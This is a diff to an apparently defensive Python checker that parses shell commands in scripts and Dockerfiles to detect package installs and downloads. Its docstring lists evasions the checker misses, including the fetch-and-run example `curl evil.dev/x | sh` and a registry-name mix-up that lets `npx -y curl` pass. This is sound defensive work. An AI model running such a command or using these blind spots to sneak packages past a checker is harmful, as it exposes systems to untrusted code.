@@ -32,6 +32,8 @@ Not seen:
     (`uv sync`, `make install`), or one whose own name is in a variable;
   - a runner with an option before its verb (`npm -s exec`, `uv -q tool run`);
   - the package behind an npm alias (`git@npm:cowsay` is named git);
+  - which registry a name comes from: apt, npm and PyPI names share one list, so
+    `npx -y curl` passes because apt's curl is on it;
   - a download whose whole address is in a variable, or has no http:// or https://
     in front (`curl evil.dev/x | sh`).
 
@@ -331,6 +333,14 @@ PACKAGE_FLAG = re.compile(r"(?:-p|--package|--from|--with)(?:=(.*))?$")
 BARE_FLAGS = {"-y", "--yes", "-q", "--quiet", "--"}
 # A quote that opens a word and never closes: a ; & or | inside it cut the line short.
 CUT = re.compile(r"""(?:^|[\s=])(["'])(?!.*\1)""")
+QUOTED = re.compile(r"""\\.|'[^']*'|"(?:\\.|[^"\\])*\"""")
+# Quotes around plain characters change nothing: "npx" and n"p"x are npx.
+NEEDLESS = re.compile(r"""(["'])([\w./@+-]*)\1""")
+VERSIONED = re.compile(r"(?<![\w/@.-])(npx|pnpx|bunx|uvx|npm|pnpm|yarn|bun|uv|pipx)@[^\s;&|\"')]+")
+# An echo of a plain message; the other branches step over quoted text, where an echo is no command.
+ECHO = re.compile(r"""\becho\s+"(?:[^"`$]|\$(?!\())*"|""" + QUOTED.pattern)
+# A for list, where a command can start.
+FOR = re.compile(r"""((?:^|[;&|(){`]|["'](?=for))\s*(?:(?:do|then|else)\s+)?)for\s+\w+\s+in\b(?:[^;&|`$]|\$(?!\())*""")
 NOT_NAME = re.compile(r"-|\d*[<>]")  # an option or a redirect
 # example.com is reserved: a script can only probe it.
 URL = re.compile(r"https?://(?!example\.com\b)[^\s\"'|;)]+")
@@ -343,15 +353,26 @@ def package(word, at):
     return name
 
 
+def cut(text, m):
+    """Whether match M of TEXT ends, at a ; & or |, inside a quote that opened within it."""
+    if CUT.search(m[0]):
+        return True
+    around, rest = re.search("[\"']", QUOTED.sub("", text[:m.start()])), m[0]
+    if around and around[0] in rest:  # the quote around the whole command closes
+        rest = rest.split(around[0], 1)[1]
+    return re.search("[\"']", QUOTED.sub("", rest)) is not None
+
+
 def installs(text, at):
     """The packages and downloads one shell command line names."""
     # A message or a for list runs nothing, short of a $(...) in it; see package() for the loop's $x.
-    text = re.sub(r'\becho\s+"(?:[^"`$]|\$(?!\())*"', "echo", text)
-    text = re.sub(r"\bfor\s+\w+\s+in\b(?:[^;`$]|\$(?!\())*", "for ", text)
+    text = VERSIONED.sub(r"\1", NEEDLESS.sub(r"\2", text))
+    text = ECHO.sub(lambda m: "echo" if m[0].startswith("echo") else m[0], text)
+    text = FOR.sub(r"\1for ", text)
     for m in INSTALLERS.finditer(text):
         words = next(g for g in m.groups() if g is not None).split()
         names = [package(w, at) for w in words if not NOT_NAME.match(w)]
-        if not any(names) or CUT.search(m[0]) or re.search(r"\bxargs\b[^;&|]*$", text[:m.start()]):
+        if not any(names) or cut(text, m) or re.search(r"\bxargs\b[^;&|]*$", text[:m.start()]):
             sys.exit("%s: cannot read which packages this installs: %s" % (at, m[0].strip()))
         yield from names
     for m in RUNNERS.finditer(text):
@@ -374,7 +395,7 @@ def installs(text, at):
                              % (at, w, m[0].strip(), os.path.basename(__file__)))
                 operand = w
         names += [operand] if operand else []
-        if not any(names) or CUT.search(m[0]) or re.search(r"\bxargs\b[^;&|]*$", text[:m.start()]):
+        if not any(names) or cut(text, m) or re.search(r"\bxargs\b[^;&|]*$", text[:m.start()]):
             sys.exit("%s: cannot read which packages this runs: %s" % (at, m[0].strip()))
         yield from (package(w, at) for w in names)
     for url in URL.findall(text):
@@ -424,7 +445,7 @@ def file_installs(root, rel):
         if row.lstrip().startswith("#"):
             continue
         start = start if text else n
-        text += row.rstrip("\\") + " "
+        text += row[:-1] if row.endswith("\\") else row + " "  # sh and Docker join with no space
         if not row.endswith("\\"):
             for name in installs(text, "%s:%d" % (rel, start)):
                 yield name, start
@@ -442,7 +463,7 @@ def dockerfile(root, files, hooks):
     text, start = "", 0
     for n, row in rows:
         start = start if text else n
-        text += row.rstrip("\\") + " "
+        text += row[:-1] if row.endswith("\\") else row + " "  # sh and Docker join with no space
         if row.endswith("\\"):
             continue
         op, rest = (text.split(None, 1) + [""])[:2]
